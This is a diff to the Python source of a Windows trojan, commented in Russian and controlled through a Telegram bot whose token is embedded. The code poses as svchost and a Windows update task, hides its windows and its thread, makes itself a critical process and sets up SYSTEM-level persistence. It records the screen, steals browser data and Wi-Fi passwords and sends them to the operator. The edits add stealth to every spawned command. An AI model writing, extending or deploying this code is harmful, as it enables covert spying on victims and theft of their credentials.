@@ -33,11 +33,25 @@ from PIL import ImageGrab
 BOT_TOKEN = "8865847420:AAEMkiEeZ1j_2oBJBiyfVPW_1WKFMhI3Hco"
 CHANNEL_ID = "-1004391078050"
 ALLOWED_USER = None
+GS_DURATION = 10       # секунд для /gs
+GS_FPS = 10
 # ============================================
 
 API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 _recording_lock = threading.Lock()
 _PC_NUMBER = None
+
+# Флаг, чтобы дочерние процессы не показывали окно консоли
+CREATE_NO_WINDOW = 0x08000000
+
+def run_hidden(cmd, **kwargs):
+    """Запускает команду без всплывающего окна консоли"""
+    kwargs.setdefault("stdout", subprocess.DEVNULL)
+    kwargs.setdefault("stderr", subprocess.DEVNULL)
+    try:
+        return subprocess.run(cmd, creationflags=CREATE_NO_WINDOW, **kwargs)
+    except Exception:
+        return None
 
 # ================= НОМЕР ПК =================
 
@@ -56,7 +70,7 @@ def get_computer_number():
                 if data.isdigit() and 1000 <= int(data) <= 9999:
                     _PC_NUMBER = int(data)
                     return _PC_NUMBER
-        import uuid, random
+        import uuid
         raw = socket.gethostname() + str(uuid.getnode()) + str(time.time())
         num = (abs(hash(raw)) % 9000) + 1000
         with open(cfg_file, "w", encoding="utf-8") as f:
@@ -70,10 +84,29 @@ def get_computer_number():
 # ================= SINGLE INSTANCE =================
 
 def is_already_running():
+    # 1) глобальный mutex
     try:
         win32event.CreateMutex(None, False, "Global\\WinUpdateSvcMutex")
-        if win32api.GetLastError() == 183:  # ERROR_ALREADY_EXISTS
+        if win32api.GetLastError() == 183:
             return True
+    except Exception:
+        pass
+
+    # 2) проверка по имени процесса и пути
+    try:
+        me = os.getpid()
+        for p in psutil.process_iter(["pid", "name"]):
+            try:
+                if p.info["pid"] == me:
+                    continue
+                name = (p.info["name"] or "").lower()
+                if name != "svchost.exe":
+                    continue
+                exe = p.exe().lower()
+                if any(x in exe for x in ("windowsupdate", "\\caches\\", "\\logs\\")):
+                    return True
+            except Exception:
+                continue
     except Exception:
         pass
     return False
@@ -90,9 +123,8 @@ def hide_and_protect():
         if hwnd:
             ctypes.windll.user32.ShowWindow(hwnd, 0)
 
-        h_thread = kernel32.GetCurrentThread()
         try:
-            ntdll.NtSetInformationThread(h_thread, 0x11, None, 0)
+            ntdll.NtSetInformationThread(kernel32.GetCurrentThread(), 0x11, None, 0)
         except Exception:
             pass
 
@@ -122,11 +154,17 @@ def hide_and_protect():
         except Exception:
             pass
 
+        is_admin = False
         try:
-            ntdll.RtlSetProcessIsCritical(1, 0, 0)
-            critical = True
+            is_admin = bool(ctypes.windll.shell32.IsUserAnAdmin())
         except Exception:
-            critical = False
+            pass
+        if is_admin:
+            try:
+                ntdll.RtlSetProcessIsCritical(1, 0, 0)
+                critical = True
+            except Exception:
+                critical = False
     except Exception:
         pass
     return critical
@@ -168,9 +206,7 @@ def unset_critical_and_cleanup():
         except Exception:
             pass
 
-    startup = os.path.join(
-        appdata, "Microsoft", "Windows", "Start Menu", "Programs", "Startup"
-    )
+    startup = os.path.join(appdata, "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
     for old in ("OneDriveSync.bat", "svchost.exe", "svchost.lnk", "svchost.bat"):
         p = os.path.join(startup, old)
         try:
@@ -179,21 +215,8 @@ def unset_critical_and_cleanup():
         except Exception:
             pass
 
-    try:
-        subprocess.run(
-            ["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"],
-            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
-        )
-    except Exception:
-        pass
-
-    try:
-        subprocess.run(
-            ["sc", "delete", "WinUpdateSvc"],
-            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
-        )
-    except Exception:
-        pass
+    run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
+    run_hidden(["sc", "delete", "WinUpdateSvc"])
 
     try:
         import winreg
@@ -218,7 +241,7 @@ def unset_critical_and_cleanup():
         pass
 
     try:
-        send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Копии, автозагрузка и задача удалены. Выход.")
+        send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Всё удалено, выход.")
     except Exception:
         pass
     time.sleep(1)
@@ -259,7 +282,7 @@ def send_screenshot(img_bytes, caption="📸 Скриншот ПК"):
     except Exception:
         return False
 
-def send_video(path, caption="🎥 Запись экрана (30 сек)"):
+def send_video(path, caption="🎥 Запись экрана"):
     try:
         with open(path, "rb") as f:
             files = {"video": ("record.mp4", f, "video/mp4")}
@@ -361,7 +384,7 @@ def record_microphone_to_wav(path, duration):
     finally:
         p.terminate()
 
-def record_screen(duration=30, fps=10):
+def record_screen(duration=GS_DURATION, fps=GS_FPS):
     if not _recording_lock.acquire(blocking=False):
         return False
     try:
@@ -427,7 +450,7 @@ def record_screen(duration=30, fps=10):
                     "-shortest",
                     video_final,
                 ]
-                subprocess.run(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=60)
+                run_hidden(cmd, timeout=60)
                 if os.path.exists(video_final) and os.path.getsize(video_final) > 0:
                     final_path = video_final
         except Exception as e:
@@ -435,7 +458,7 @@ def record_screen(duration=30, fps=10):
 
         ok = False
         if frames_sent > 0 and os.path.exists(final_path):
-            ok = send_video(final_path)
+            ok = send_video(final_path, caption=f"🎥 Запись экрана ({duration} сек)")
 
         shutil.rmtree(tmp_dir, ignore_errors=True)
         return ok
@@ -564,17 +587,17 @@ def collect_browser_data(out_dir):
 def collect_wifi_passwords():
     lines = []
     try:
-        out = subprocess.check_output(
-            ["netsh", "wlan", "show", "profiles"], text=True, errors="ignore"
-        )
+        r = run_hidden(["netsh", "wlan", "show", "profiles"], text=True, errors="ignore")
+        out = r.stdout if r else ""
         profiles = re.findall(r"All User Profile\s*:\s*(.+)", out)
         for prof in profiles:
             prof = prof.strip()
             try:
-                detail = subprocess.check_output(
+                r2 = run_hidden(
                     ["netsh", "wlan", "show", "profile", f"name={prof}", "key=clear"],
                     text=True, errors="ignore",
                 )
+                detail = r2.stdout if r2 else ""
                 key_m = re.search(r"Key Content\s*:\s*(.+)", detail)
                 key = key_m.group(1).strip() if key_m else "(нет/недоступно)"
                 lines.append(f"{prof} : {key}")
@@ -663,7 +686,7 @@ def handle_command(text):
         return
 
     if low.startswith("/gs"):
-        threading.Thread(target=record_screen, args=(30, 10), daemon=True).start()
+        threading.Thread(target=record_screen, args=(GS_DURATION, GS_FPS), daemon=True).start()
         return
 
     if low.startswith("/steal"):
@@ -674,8 +697,7 @@ def handle_command(text):
         parts = t.split()
         my_num = get_computer_number()
         if len(parts) >= 2 and parts[1].isdigit():
-            target = int(parts[1])
-            if target == my_num:
+            if int(parts[1]) == my_num:
                 threading.Thread(target=unset_critical_and_cleanup, daemon=True).start()
         return
 
@@ -738,16 +760,12 @@ def install_as_scheduled_task():
         return False
     exe = sys.executable
     try:
-        subprocess.run(
+        run_hidden(
             ["schtasks", "/Create", "/TN", "WindowsUpdateTask",
              "/TR", f'"{exe}"', "/SC", "ONSTART",
-             "/RU", "SYSTEM", "/RL", "HIGHEST", "/F"],
-            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, check=True
+             "/RU", "SYSTEM", "/RL", "HIGHEST", "/F"]
         )
-        subprocess.run(
-            ["schtasks", "/Run", "/TN", "WindowsUpdateTask"],
-            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
-        )
+        run_hidden(["schtasks", "/Run", "/TN", "WindowsUpdateTask"])
         return True
     except Exception:
         return False
@@ -757,15 +775,9 @@ def add_to_startup():
         return
 
     # если задача SYSTEM уже есть — не дублируем
-    try:
-        r = subprocess.run(
-            ["schtasks", "/Query", "/TN", "WindowsUpdateTask"],
-            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
-        )
-        if r.returncode == 0:
-            return
-    except Exception:
-        pass
+    r = run_hidden(["schtasks", "/Query", "/TN", "WindowsUpdateTask"])
+    if r is not None and r.returncode == 0:
+        return
 
     startup = os.path.join(
         os.environ.get("APPDATA", ""),
@@ -783,14 +795,6 @@ def add_to_startup():
 
     copies = ensure_copies()
     target = copies[0] if copies else sys.executable
-
-    bat = os.path.join(startup, "OneDriveSync.bat")
-    try:
-        with open(bat, "w") as f:
-            f.write(f'@echo off\nstart "" "{target}"\n')
-        subprocess.run(["attrib", "+h", bat], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-    except Exception:
-        pass
 
     try:
         import winreg
@@ -842,8 +846,8 @@ def main():
             send_message("⚠️ Запуск без прав администратора. Критичность и SYSTEM-задача не установлены.")
 
     critical = hide_and_protect()
-    if not critical:
-        send_message("⚠️ Критичность (RtlSetProcessIsCritical) не установлена — нужны права SYSTEM/админа.")
+    if not critical and is_admin:
+        send_message("⚠️ Критичность не установлена, несмотря на права админа.")
 
     threading.Thread(target=block_terminate_self, daemon=True).start()
     add_to_startup()
